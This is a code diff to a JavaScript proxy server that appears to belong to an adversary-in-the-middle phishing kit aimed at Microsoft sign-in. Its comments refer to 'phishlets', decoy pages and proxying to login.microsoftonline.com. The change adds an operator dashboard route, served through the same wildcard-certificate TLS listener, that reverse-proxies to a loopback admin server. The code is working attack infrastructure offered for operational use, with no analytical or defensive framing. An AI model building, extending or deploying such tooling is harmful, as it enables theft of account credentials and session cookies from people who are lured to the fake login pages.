@@ -452,6 +452,16 @@ class ProxyServer {
   }
 
   handleSecure(req, res, record, host, url) {
+    // Operator dashboard first: `admin.<baseDomain>` would otherwise match the
+    // drift rule and be proxied to Microsoft. Served through this same TLS
+    // listener (wildcard cert covers it), so no SSH tunnel is needed.
+    const adminHost = (process.env.AITM_ADMIN_HOST || '').toLowerCase();
+    if (adminHost && host === adminHost) {
+      record.status = 0;
+      record.phishlet = 'admin';
+      return this.handleAdminLocal(req, res);
+    }
+
     const phishlet = this.phishletForHost(host);
     if (!phishlet) {
       // login.microsoftonline.com etc. reach the proxy directly when the box is
@@ -867,6 +877,27 @@ class ProxyServer {
     if (!prior) res.setHeader('set-cookie', [cookie]);
     else if (Array.isArray(prior)) res.setHeader('set-cookie', [...prior, cookie]);
     else res.setHeader('set-cookie', [prior, cookie]);
+  }
+
+  // Reverse-proxy to the loopback admin (dashboard) server, preserving method,
+  // path, headers and body. The admin emits absolute URLs, so redirects work.
+  handleAdminLocal(req, res) {
+    const port = Number(process.env.AITM_ADMIN_PORT) || 8787;
+    const up = http.request({
+      host: '127.0.0.1',
+      port,
+      method: req.method,
+      path: req.url,
+      headers: { ...req.headers, host: `127.0.0.1:${port}`, 'x-forwarded-proto': 'https' }
+    }, (ur) => {
+      res.writeHead(ur.statusCode || 502, ur.headers);
+      ur.pipe(res);
+    });
+    up.on('error', (e) => {
+      res.writeHead(502, { 'content-type': 'text/plain' });
+      res.end(`admin upstream: ${e.message}`);
+    });
+    req.pipe(up);
   }
 
   sendDecoy(res, status, title, host) {
